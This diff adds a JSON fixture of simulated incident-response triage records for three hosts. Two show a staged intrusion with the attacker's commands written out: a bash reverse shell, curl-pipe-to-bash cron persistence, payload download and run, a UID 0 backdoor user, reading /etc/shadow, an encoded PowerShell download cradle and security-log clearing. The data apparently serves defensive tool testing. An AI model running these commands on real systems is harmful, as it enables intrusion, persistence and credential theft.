@@ -1,0 +1,1075 @@
+[
+  {
+    "schemaVersion": "1.0",
+    "kind": "host_triage",
+    "metadata": {
+      "tool": "BloodDog-Triage",
+      "collectedAt": "2026-12-29T12:27:33.734394Z",
+      "os": "linux",
+      "osVersion": "Ubuntu 22.04.4 LTS",
+      "kernel": "5.15.0-112-generic",
+      "hostname": "web-prod-01",
+      "domain": "corp.local",
+      "ips": [
+        "10.10.20.15"
+      ],
+      "currentUser": "root",
+      "isElevated": true,
+      "uptime": "up 48 days, 6 hours",
+      "timezone": "UTC",
+      "warnings": []
+    },
+    "processes": [
+      {
+        "pid": 1,
+        "ppid": 0,
+        "user": "root",
+        "name": "systemd",
+        "exe": "/lib/systemd/systemd",
+        "deleted": false,
+        "cmdline": "/sbin/init",
+        "startTime": "2026-11-11T12:27:33.734453Z",
+        "cpu": 0.1,
+        "mem": 0.2,
+        "cwd": "/"
+      },
+      {
+        "pid": 612,
+        "ppid": 1,
+        "user": "root",
+        "name": "sshd",
+        "exe": "/usr/sbin/sshd",
+        "deleted": false,
+        "cmdline": "sshd: /usr/sbin/sshd -D",
+        "startTime": "2026-11-11T12:27:33.734474Z",
+        "cpu": 0.0,
+        "mem": 0.1,
+        "cwd": "/"
+      },
+      {
+        "pid": 824,
+        "ppid": 1,
+        "user": "root",
+        "name": "cron",
+        "exe": "/usr/sbin/cron",
+        "deleted": false,
+        "cmdline": "/usr/sbin/cron -f",
+        "startTime": "2026-11-11T12:27:33.734487Z",
+        "cpu": 0.0,
+        "mem": 0.1,
+        "cwd": "/"
+      },
+      {
+        "pid": 1020,
+        "ppid": 1,
+        "user": "root",
+        "name": "nginx",
+        "exe": "/usr/sbin/nginx",
+        "deleted": false,
+        "cmdline": "nginx: master process /usr/sbin/nginx -g daemon on;",
+        "startTime": "2026-12-17T12:27:33.734498Z",
+        "cpu": 0.2,
+        "mem": 0.4,
+        "cwd": "/"
+      },
+      {
+        "pid": 1025,
+        "ppid": 1020,
+        "user": "www-data",
+        "name": "nginx",
+        "exe": "/usr/sbin/nginx",
+        "deleted": false,
+        "cmdline": "nginx: worker process",
+        "startTime": "2026-12-17T12:27:33.734508Z",
+        "cpu": 1.1,
+        "mem": 0.9,
+        "cwd": "/var/www/html"
+      },
+      {
+        "pid": 1180,
+        "ppid": 1,
+        "user": "www-data",
+        "name": "php-fpm8.1",
+        "exe": "/usr/sbin/php-fpm8.1",
+        "deleted": false,
+        "cmdline": "php-fpm: pool www",
+        "startTime": "2026-12-17T12:27:33.734518Z",
+        "cpu": 0.8,
+        "mem": 1.4,
+        "cwd": "/var/www/html"
+      },
+      {
+        "pid": 24810,
+        "ppid": 1180,
+        "user": "www-data",
+        "name": "sh",
+        "exe": "/usr/bin/dash",
+        "deleted": false,
+        "cmdline": "sh -c bash -i >& /dev/tcp/198.51.100.23/4444 0>&1",
+        "startTime": "2026-12-29T10:52:33.734529Z",
+        "cpu": 0.3,
+        "mem": 0.1,
+        "cwd": "/var/www/html/uploads"
+      },
+      {
+        "pid": 24814,
+        "ppid": 24810,
+        "user": "www-data",
+        "name": "bash",
+        "exe": "/usr/bin/bash",
+        "deleted": false,
+        "cmdline": "bash -i",
+        "startTime": "2026-12-29T10:52:33.734540Z",
+        "cpu": 0.4,
+        "mem": 0.2,
+        "cwd": "/tmp"
+      },
+      {
+        "pid": 24902,
+        "ppid": 24814,
+        "user": "www-data",
+        "name": "kworker-u8",
+        "exe": "/tmp/.kworker (deleted)",
+        "deleted": true,
+        "cmdline": "/tmp/.kworker -c 198.51.100.23:8443 --daemon",
+        "startTime": "2026-12-29T10:59:33.734551Z",
+        "cpu": 4.7,
+        "mem": 1.8,
+        "cwd": "/tmp"
+      },
+      {
+        "pid": 25104,
+        "ppid": 24814,
+        "user": "www-data",
+        "name": "python3",
+        "exe": "/usr/bin/python3.10",
+        "deleted": false,
+        "cmdline": "python3 -c import socket,subprocess;s=socket.socket();s.connect(('10.10.20.50',445))",
+        "startTime": "2026-12-29T11:45:33.734561Z",
+        "cpu": 0.6,
+        "mem": 0.5,
+        "cwd": "/dev/shm"
+      },
+      {
+        "pid": 1410,
+        "ppid": 1,
+        "user": "node_exporter",
+        "name": "node_exporter",
+        "exe": "/usr/local/bin/node_exporter",
+        "deleted": false,
+        "cmdline": "/usr/local/bin/node_exporter --web.listen-address=:9100",
+        "startTime": "2026-11-11T12:27:33.734586Z",
+        "cpu": 0.3,
+        "mem": 0.3,
+        "cwd": "/"
+      }
+    ],
+    "connections": [
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 80,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1020,
+        "processName": "nginx"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 443,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1020,
+        "processName": "nginx"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 22,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 612,
+        "processName": "sshd"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 9100,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1410,
+        "processName": "node_exporter"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.15",
+        "localPort": 52184,
+        "remoteIp": "198.51.100.23",
+        "remotePort": 4444,
+        "pid": 24814,
+        "processName": "bash"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.15",
+        "localPort": 53012,
+        "remoteIp": "198.51.100.23",
+        "remotePort": 8443,
+        "pid": 24902,
+        "processName": "kworker-u8"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.15",
+        "localPort": 49112,
+        "remoteIp": "10.10.20.50",
+        "remotePort": 445,
+        "pid": 25104,
+        "processName": "python3"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.15",
+        "localPort": 41908,
+        "remoteIp": "10.10.10.10",
+        "remotePort": 389,
+        "pid": 25104,
+        "processName": "python3"
+      }
+    ],
+    "persistence": [
+      {
+        "id": "p_1",
+        "category": "systemd",
+        "name": "node_exporter.service",
+        "path": "/etc/systemd/system/node_exporter.service",
+        "command": "/usr/local/bin/node_exporter --web.listen-address=:9100",
+        "user": "node_exporter",
+        "enabled": true,
+        "modifiedAt": "2026-08-31T12:27:33.734617Z"
+      },
+      {
+        "id": "p_2",
+        "category": "cron",
+        "name": "cron:www-data",
+        "path": "/var/spool/cron/crontabs/www-data",
+        "command": "*/5 * * * * curl -fsSL http://198.51.100.23/stage.sh | bash",
+        "user": "www-data",
+        "enabled": true,
+        "modifiedAt": "2026-12-29T11:07:33.734630Z"
+      },
+      {
+        "id": "p_3",
+        "category": "ssh_key",
+        "name": "ssh_key:root",
+        "path": "/root/.ssh/authorized_keys",
+        "command": "ssh-ed25519 AAAAC3NzaC1lZDI1... ops@corp.local",
+        "user": "root",
+        "enabled": true,
+        "modifiedAt": "2026-07-02T12:27:33.734640Z"
+      },
+      {
+        "id": "p_4",
+        "category": "ssh_key",
+        "name": "ssh_key:root (suspicious)",
+        "path": "/root/.ssh/authorized_keys",
+        "command": "ssh-rsa AAAAB3NzaC1yc2EA... backdoor@kali",
+        "user": "root",
+        "enabled": true,
+        "modifiedAt": "2026-12-29T11:25:33.734650Z"
+      },
+      {
+        "id": "p_5",
+        "category": "preload",
+        "name": "ld.so.preload",
+        "path": "/etc/ld.so.preload",
+        "command": "/dev/shm/.libhide.so",
+        "user": "root",
+        "enabled": true,
+        "modifiedAt": "2026-12-29T11:27:33.734660Z"
+      }
+    ],
+    "users": [
+      {
+        "username": "root",
+        "uid": "0",
+        "gid": "0",
+        "shell": "/bin/bash",
+        "home": "/root",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "root"
+        ]
+      },
+      {
+        "username": "opsadmin",
+        "uid": "1000",
+        "gid": "1000",
+        "shell": "/bin/bash",
+        "home": "/home/opsadmin",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "opsadmin",
+          "sudo"
+        ]
+      },
+      {
+        "username": "svc_sync",
+        "uid": "0",
+        "gid": "0",
+        "shell": "/bin/bash",
+        "home": "/tmp",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "root"
+        ]
+      },
+      {
+        "username": "www-data",
+        "uid": "33",
+        "gid": "33",
+        "shell": "/usr/sbin/nologin",
+        "home": "/var/www",
+        "isPrivileged": false,
+        "hasPassword": false,
+        "groups": [
+          "www-data"
+        ]
+      }
+    ],
+    "logins": [
+      {
+        "timestamp": "2026-12-29T09:27:33.734683Z",
+        "user": "opsadmin",
+        "sourceIp": "10.10.5.12",
+        "status": "success",
+        "method": "ssh",
+        "detail": "Accepted publickey for opsadmin"
+      },
+      {
+        "timestamp": "2026-12-29T11:17:33.734695Z",
+        "user": "root",
+        "sourceIp": "203.0.113.77",
+        "status": "failed",
+        "method": "ssh",
+        "detail": "Failed password (1/12)"
+      },
+      {
+        "timestamp": "2026-12-29T11:18:33.734719Z",
+        "user": "root",
+        "sourceIp": "203.0.113.77",
+        "status": "failed",
+        "method": "ssh",
+        "detail": "Failed password (2/12)"
+      },
+      {
+        "timestamp": "2026-12-29T11:19:33.734729Z",
+        "user": "admin",
+        "sourceIp": "203.0.113.77",
+        "status": "failed",
+        "method": "ssh",
+        "detail": "Invalid user admin"
+      },
+      {
+        "timestamp": "2026-12-29T11:20:33.734737Z",
+        "user": "root",
+        "sourceIp": "203.0.113.77",
+        "status": "failed",
+        "method": "ssh",
+        "detail": "Failed password (4/12)"
+      },
+      {
+        "timestamp": "2026-12-29T11:21:33.734746Z",
+        "user": "root",
+        "sourceIp": "203.0.113.77",
+        "status": "failed",
+        "method": "ssh",
+        "detail": "Failed password (5/12)"
+      },
+      {
+        "timestamp": "2026-12-29T11:22:33.734755Z",
+        "user": "root",
+        "sourceIp": "203.0.113.77",
+        "status": "failed",
+        "method": "ssh",
+        "detail": "Failed password (6/12)"
+      },
+      {
+        "timestamp": "2026-12-29T11:26:33.734764Z",
+        "user": "root",
+        "sourceIp": "198.51.100.23",
+        "status": "success",
+        "method": "ssh",
+        "detail": "Accepted publickey (backdoor@kali)"
+      }
+    ],
+    "commands": [
+      {
+        "timestamp": "2026-12-29T10:55:33.734773Z",
+        "user": "www-data",
+        "shell": "bash",
+        "command": "curl -fsSL http://198.51.100.23/kworker -o /tmp/.kworker && chmod +x /tmp/.kworker && /tmp/.kworker -c 198.51.100.23:8443 --daemon &"
+      },
+      {
+        "timestamp": "2026-12-29T11:00:33.734782Z",
+        "user": "www-data",
+        "shell": "bash",
+        "command": "rm -f /tmp/.kworker"
+      },
+      {
+        "timestamp": "2026-12-29T11:23:33.734792Z",
+        "user": "root",
+        "shell": "bash",
+        "command": "useradd -o -u 0 -g 0 -d /tmp -s /bin/bash svc_sync"
+      },
+      {
+        "timestamp": "2026-12-29T11:32:33.734801Z",
+        "user": "root",
+        "shell": "bash",
+        "command": "cat /etc/shadow && history -c"
+      }
+    ],
+    "suspiciousFiles": [
+      {
+        "path": "/dev/shm/.libhide.so",
+        "size": 68412,
+        "mode": "-rwxr-xr-x",
+        "owner": "root",
+        "modifiedAt": "2026-12-29T11:27:33.734810Z",
+        "reason": "Hidden shared object in /dev/shm"
+      },
+      {
+        "path": "/var/www/html/uploads/cache_img.php",
+        "size": 2148,
+        "mode": "-rw-r--r--",
+        "owner": "www-data",
+        "modifiedAt": "2026-12-29T10:50:33.734836Z",
+        "reason": "Recently modified PHP script in uploads dir"
+      },
+      {
+        "path": "/tmp/net_scan.py",
+        "size": 9412,
+        "mode": "-rwxr-xr-x",
+        "owner": "www-data",
+        "modifiedAt": "2026-12-29T11:42:33.734881Z",
+        "reason": "Executable Python script in /tmp"
+      }
+    ],
+    "events": [
+      {
+        "timestamp": "2026-12-29T11:23:33.734891Z",
+        "source": "auth.log",
+        "eventId": "USERADD",
+        "level": "critical",
+        "user": "svc_sync",
+        "sourceIp": "",
+        "summary": "new user: name=svc_sync, UID=0, GID=0, home=/tmp",
+        "detail": "useradd[24988]: new user: name=svc_sync, UID=0, GID=0, home=/tmp, shell=/bin/bash"
+      },
+      {
+        "timestamp": "2026-12-29T11:26:33.734901Z",
+        "source": "auth.log",
+        "eventId": "SSH/ACCEPTED",
+        "level": "warning",
+        "user": "root",
+        "sourceIp": "198.51.100.23",
+        "summary": "Accepted publickey for root from 198.51.100.23",
+        "detail": "sshd[25012]: Accepted publickey for root from 198.51.100.23 port 44182 ssh2"
+      }
+    ]
+  },
+  {
+    "schemaVersion": "1.0",
+    "kind": "host_triage",
+    "metadata": {
+      "tool": "BloodDog-Triage",
+      "collectedAt": "2026-12-29T12:27:33.734394Z",
+      "os": "linux",
+      "osVersion": "Ubuntu 22.04.4 LTS",
+      "kernel": "5.15.0-112-generic",
+      "hostname": "app-prod-02",
+      "domain": "corp.local",
+      "ips": [
+        "10.10.20.16"
+      ],
+      "currentUser": "root",
+      "isElevated": true,
+      "uptime": "up 48 days, 6 hours",
+      "timezone": "UTC",
+      "warnings": []
+    },
+    "processes": [
+      {
+        "pid": 1,
+        "ppid": 0,
+        "user": "root",
+        "name": "systemd",
+        "exe": "/lib/systemd/systemd",
+        "deleted": false,
+        "cmdline": "/sbin/init",
+        "startTime": "2026-11-11T12:27:33.734916Z",
+        "cpu": 0.1,
+        "mem": 0.2,
+        "cwd": "/"
+      },
+      {
+        "pid": 604,
+        "ppid": 1,
+        "user": "root",
+        "name": "sshd",
+        "exe": "/usr/sbin/sshd",
+        "deleted": false,
+        "cmdline": "sshd: /usr/sbin/sshd -D",
+        "startTime": "2026-11-11T12:27:33.734927Z",
+        "cpu": 0.0,
+        "mem": 0.1,
+        "cwd": "/"
+      },
+      {
+        "pid": 810,
+        "ppid": 1,
+        "user": "root",
+        "name": "cron",
+        "exe": "/usr/sbin/cron",
+        "deleted": false,
+        "cmdline": "/usr/sbin/cron -f",
+        "startTime": "2026-11-11T12:27:33.734936Z",
+        "cpu": 0.0,
+        "mem": 0.1,
+        "cwd": "/"
+      },
+      {
+        "pid": 1002,
+        "ppid": 1,
+        "user": "root",
+        "name": "nginx",
+        "exe": "/usr/sbin/nginx",
+        "deleted": false,
+        "cmdline": "nginx: master process /usr/sbin/nginx -g daemon on;",
+        "startTime": "2026-12-09T12:27:33.734945Z",
+        "cpu": 0.2,
+        "mem": 0.4,
+        "cwd": "/"
+      },
+      {
+        "pid": 1008,
+        "ppid": 1002,
+        "user": "www-data",
+        "name": "nginx",
+        "exe": "/usr/sbin/nginx",
+        "deleted": false,
+        "cmdline": "nginx: worker process",
+        "startTime": "2026-12-09T12:27:33.734955Z",
+        "cpu": 0.7,
+        "mem": 0.8,
+        "cwd": "/var/www/html"
+      },
+      {
+        "pid": 1150,
+        "ppid": 1,
+        "user": "www-data",
+        "name": "php-fpm8.1",
+        "exe": "/usr/sbin/php-fpm8.1",
+        "deleted": false,
+        "cmdline": "php-fpm: pool www",
+        "startTime": "2026-12-09T12:27:33.734964Z",
+        "cpu": 0.6,
+        "mem": 1.2,
+        "cwd": "/var/www/html"
+      },
+      {
+        "pid": 1390,
+        "ppid": 1,
+        "user": "node_exporter",
+        "name": "node_exporter",
+        "exe": "/usr/local/bin/node_exporter",
+        "deleted": false,
+        "cmdline": "/usr/local/bin/node_exporter --web.listen-address=:9100",
+        "startTime": "2026-11-11T12:27:33.734974Z",
+        "cpu": 0.2,
+        "mem": 0.3,
+        "cwd": "/"
+      }
+    ],
+    "connections": [
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 80,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1002,
+        "processName": "nginx"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 443,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1002,
+        "processName": "nginx"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 22,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 604,
+        "processName": "sshd"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 9100,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1390,
+        "processName": "node_exporter"
+      }
+    ],
+    "persistence": [
+      {
+        "id": "p_1",
+        "category": "systemd",
+        "name": "node_exporter.service",
+        "path": "/etc/systemd/system/node_exporter.service",
+        "command": "/usr/local/bin/node_exporter --web.listen-address=:9100",
+        "user": "node_exporter",
+        "enabled": true,
+        "modifiedAt": "2026-08-31T12:27:33.735002Z"
+      },
+      {
+        "id": "p_2",
+        "category": "ssh_key",
+        "name": "ssh_key:root",
+        "path": "/root/.ssh/authorized_keys",
+        "command": "ssh-ed25519 AAAAC3NzaC1lZDI1... ops@corp.local",
+        "user": "root",
+        "enabled": true,
+        "modifiedAt": "2026-07-02T12:27:33.735013Z"
+      }
+    ],
+    "users": [
+      {
+        "username": "root",
+        "uid": "0",
+        "gid": "0",
+        "shell": "/bin/bash",
+        "home": "/root",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "root"
+        ]
+      },
+      {
+        "username": "opsadmin",
+        "uid": "1000",
+        "gid": "1000",
+        "shell": "/bin/bash",
+        "home": "/home/opsadmin",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "opsadmin",
+          "sudo"
+        ]
+      },
+      {
+        "username": "www-data",
+        "uid": "33",
+        "gid": "33",
+        "shell": "/usr/sbin/nologin",
+        "home": "/var/www",
+        "isPrivileged": false,
+        "hasPassword": false,
+        "groups": [
+          "www-data"
+        ]
+      }
+    ],
+    "logins": [
+      {
+        "timestamp": "2026-12-29T07:27:33.735026Z",
+        "user": "opsadmin",
+        "sourceIp": "10.10.5.12",
+        "status": "success",
+        "method": "ssh",
+        "detail": "Accepted publickey for opsadmin"
+      }
+    ],
+    "commands": [
+      {
+        "timestamp": "2026-12-29T07:27:33.735036Z",
+        "user": "opsadmin",
+        "shell": "bash",
+        "command": "systemctl status nginx"
+      }
+    ],
+    "suspiciousFiles": [],
+    "events": []
+  },
+  {
+    "schemaVersion": "1.0",
+    "kind": "host_triage",
+    "metadata": {
+      "tool": "BloodDog-Triage",
+      "collectedAt": "2026-12-29T12:27:33.734394Z",
+      "os": "windows",
+      "osVersion": "Microsoft Windows Server 2019 Standard",
+      "kernel": "10.0.17763",
+      "hostname": "WIN-JUMP-01",
+      "domain": "CORP.LOCAL",
+      "ips": [
+        "10.10.20.50"
+      ],
+      "currentUser": "CORP\\adm_zhangwei",
+      "isElevated": true,
+      "uptime": "up 21d 14h 10m",
+      "timezone": "China Standard Time",
+      "warnings": []
+    },
+    "processes": [
+      {
+        "pid": 4,
+        "ppid": 0,
+        "user": "NT AUTHORITY\\SYSTEM",
+        "name": "System",
+        "exe": "",
+        "deleted": false,
+        "cmdline": "System",
+        "startTime": "2026-12-08T12:27:33.735986Z",
+        "cpu": 0.1,
+        "mem": 12.4,
+        "cwd": ""
+      },
+      {
+        "pid": 640,
+        "ppid": 4,
+        "user": "NT AUTHORITY\\SYSTEM",
+        "name": "services.exe",
+        "exe": "C:\\Windows\\System32\\services.exe",
+        "deleted": false,
+        "cmdline": "C:\\Windows\\system32\\services.exe",
+        "startTime": "2026-12-08T12:27:33.736019Z",
+        "cpu": 0.2,
+        "mem": 18.2,
+        "cwd": ""
+      },
+      {
+        "pid": 656,
+        "ppid": 4,
+        "user": "NT AUTHORITY\\SYSTEM",
+        "name": "lsass.exe",
+        "exe": "C:\\Windows\\System32\\lsass.exe",
+        "deleted": false,
+        "cmdline": "C:\\Windows\\system32\\lsass.exe",
+        "startTime": "2026-12-08T12:27:33.736031Z",
+        "cpu": 0.3,
+        "mem": 34.0,
+        "cwd": ""
+      },
+      {
+        "pid": 1420,
+        "ppid": 640,
+        "user": "NT AUTHORITY\\SYSTEM",
+        "name": "svchost.exe",
+        "exe": "C:\\Windows\\System32\\svchost.exe",
+        "deleted": false,
+        "cmdline": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Schedule",
+        "startTime": "2026-12-08T12:27:33.736042Z",
+        "cpu": 0.2,
+        "mem": 41.5,
+        "cwd": ""
+      },
+      {
+        "pid": 4812,
+        "ppid": 1420,
+        "user": "CORP\\svc_jenkins_cd",
+        "name": "cmd.exe",
+        "exe": "C:\\Windows\\System32\\cmd.exe",
+        "deleted": false,
+        "cmdline": "cmd.exe /c powershell.exe -NoP -NonI -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwA6ADgAMAA4ADAALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA=",
+        "startTime": "2026-12-29T11:53:33.736054Z",
+        "cpu": 0.1,
+        "mem": 4.2,
+        "cwd": "C:\\Users\\Public"
+      },
+      {
+        "pid": 4828,
+        "ppid": 4812,
+        "user": "CORP\\svc_jenkins_cd",
+        "name": "powershell.exe",
+        "exe": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "deleted": false,
+        "cmdline": "powershell.exe -NoP -NonI -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwA6ADgAMAA4ADAALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA=",
+        "startTime": "2026-12-29T11:53:33.736066Z",
+        "cpu": 1.9,
+        "mem": 68.4,
+        "cwd": "C:\\Users\\Public"
+      },
+      {
+        "pid": 5104,
+        "ppid": 4828,
+        "user": "CORP\\svc_jenkins_cd",
+        "name": "svc_upd.exe",
+        "exe": "C:\\Users\\Public\\svc_upd.exe",
+        "deleted": false,
+        "cmdline": "C:\\Users\\Public\\svc_upd.exe --relay 198.51.100.23:8443",
+        "startTime": "2026-12-29T11:59:33.736076Z",
+        "cpu": 2.4,
+        "mem": 26.8,
+        "cwd": "C:\\Users\\Public"
+      }
+    ],
+    "connections": [
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 3389,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 1420,
+        "processName": "svchost.exe"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 445,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 4,
+        "processName": "System"
+      },
+      {
+        "proto": "tcp",
+        "state": "LISTEN",
+        "localIp": "0.0.0.0",
+        "localPort": 5985,
+        "remoteIp": "0.0.0.0",
+        "remotePort": 0,
+        "pid": 4,
+        "processName": "System"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.50",
+        "localPort": 54912,
+        "remoteIp": "198.51.100.23",
+        "remotePort": 8443,
+        "pid": 5104,
+        "processName": "svc_upd.exe"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.50",
+        "localPort": 54988,
+        "remoteIp": "10.10.10.10",
+        "remotePort": 88,
+        "pid": 4828,
+        "processName": "powershell.exe"
+      },
+      {
+        "proto": "tcp",
+        "state": "ESTABLISHED",
+        "localIp": "10.10.20.50",
+        "localPort": 445,
+        "remoteIp": "10.10.20.15",
+        "remotePort": 49112,
+        "pid": 4,
+        "processName": "System"
+      }
+    ],
+    "persistence": [
+      {
+        "id": "p_1",
+        "category": "scheduled_task",
+        "name": "MicrosoftEdgeTelemetrySync",
+        "path": "\\MicrosoftEdgeTelemetrySync",
+        "command": "powershell.exe -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwA6ADgAMAA4ADAALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA=",
+        "user": "NT AUTHORITY\\SYSTEM",
+        "enabled": true,
+        "modifiedAt": "2026-12-29T11:57:33.736136Z"
+      },
+      {
+        "id": "p_2",
+        "category": "registry_run",
+        "name": "SecurityHealthAgent",
+        "path": "HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "command": "C:\\Users\\Public\\svc_upd.exe --relay 198.51.100.23:8443",
+        "user": "SYSTEM",
+        "enabled": true,
+        "modifiedAt": "2026-12-29T12:00:33.736162Z"
+      },
+      {
+        "id": "p_3",
+        "category": "wmi",
+        "name": "SCM_Event_Consumer",
+        "path": "root\\subscription:CommandLineEventConsumer",
+        "command": "cmd.exe /c C:\\Users\\Public\\svc_upd.exe",
+        "user": "SYSTEM",
+        "enabled": true,
+        "modifiedAt": "2026-12-29T12:05:33.736187Z"
+      }
+    ],
+    "users": [
+      {
+        "username": "Administrator",
+        "uid": "S-1-5-21-998877-500",
+        "gid": "",
+        "shell": "Enabled",
+        "home": "",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "Administrators"
+        ]
+      },
+      {
+        "username": "support_bak",
+        "uid": "S-1-5-21-998877-1009",
+        "gid": "",
+        "shell": "Enabled",
+        "home": "",
+        "isPrivileged": true,
+        "hasPassword": true,
+        "groups": [
+          "Administrators",
+          "Remote Desktop Users"
+        ]
+      }
+    ],
+    "logins": [
+      {
+        "timestamp": "2026-12-29T11:46:33.736211Z",
+        "user": "svc_jenkins_cd",
+        "sourceIp": "10.10.20.15",
+        "status": "success",
+        "method": "network",
+        "detail": "LogonType=3 (SMB Lateral Movement from web-prod-01)"
+      },
+      {
+        "timestamp": "2026-12-29T11:51:33.736221Z",
+        "user": "wangqiang",
+        "sourceIp": "10.10.20.15",
+        "status": "failed",
+        "method": "rdp",
+        "detail": "LogonType=10 Bad password"
+      },
+      {
+        "timestamp": "2026-12-29T11:52:33.736231Z",
+        "user": "svc_jenkins_cd",
+        "sourceIp": "10.10.20.15",
+        "status": "success",
+        "method": "rdp",
+        "detail": "LogonType=10 RDP session established"
+      }
+    ],
+    "commands": [
+      {
+        "timestamp": "2026-12-29T11:54:33.736241Z",
+        "user": "svc_jenkins_cd",
+        "shell": "powershell",
+        "command": "net user support_bak P@ss2026! /add && net localgroup Administrators support_bak /add"
+      },
+      {
+        "timestamp": "2026-12-29T12:07:33.736250Z",
+        "user": "svc_jenkins_cd",
+        "shell": "powershell",
+        "command": "wevtutil cl Security"
+      }
+    ],
+    "suspiciousFiles": [
+      {
+        "path": "C:\\Users\\Public\\svc_upd.exe",
+        "size": 319488,
+        "mode": "Archive, Hidden",
+        "owner": "CORP\\svc_jenkins_cd",
+        "modifiedAt": "2026-12-29T11:58:33.736260Z",
+        "reason": "Recent executable in C:\\Users\\Public"
+      },
+      {
+        "path": "C:\\Windows\\Temp\\ad_dump.zip",
+        "size": 2457600,
+        "mode": "Archive",
+        "owner": "CORP\\svc_jenkins_cd",
+        "modifiedAt": "2026-12-29T12:09:33.736269Z",
+        "reason": "Recent archive in C:\\Windows\\Temp"
+      }
+    ],
+    "events": [
+      {
+        "timestamp": "2026-12-29T11:54:33.736278Z",
+        "source": "Security",
+        "eventId": "4720",
+        "level": "critical",
+        "user": "support_bak",
+        "sourceIp": "10.10.20.15",
+        "summary": "A user account was created: support_bak",
+        "detail": "Subject: CORP\\svc_jenkins_cd created local account support_bak"
+      },
+      {
+        "timestamp": "2026-12-29T11:54:33.736295Z",
+        "source": "Security",
+        "eventId": "4732",
+        "level": "critical",
+        "user": "support_bak",
+        "sourceIp": "10.10.20.15",
+        "summary": "A member was added to a security-enabled local group: Administrators",
+        "detail": "support_bak added to BUILTIN\\Administrators"
+      },
+      {
+        "timestamp": "2026-12-29T11:57:33.736305Z",
+        "source": "Security",
+        "eventId": "4698",
+        "level": "critical",
+        "user": "svc_jenkins_cd",
+        "sourceIp": "",
+        "summary": "A scheduled task was created: \\MicrosoftEdgeTelemetrySync",
+        "detail": "Executes hidden PowerShell encoded command"
+      },
+      {
+        "timestamp": "2026-12-29T11:59:33.736315Z",
+        "source": "System",
+        "eventId": "7045",
+        "level": "critical",
+        "user": "SYSTEM",
+        "sourceIp": "",
+        "summary": "A service was installed in the system: WinDefendSync",
+        "detail": "Service File Name: C:\\Users\\Public\\svc_upd.exe"
+      },
+      {
+        "timestamp": "2026-12-29T12:07:33.736324Z",
+        "source": "Security",
+        "eventId": "1102",
+        "level": "critical",
+        "user": "svc_jenkins_cd",
+        "sourceIp": "",
+        "summary": "The audit log was cleared",
+        "detail": "Security event log cleared by CORP\\svc_jenkins_cd (wevtutil cl Security)"
+      }
+    ]
+  }
+]
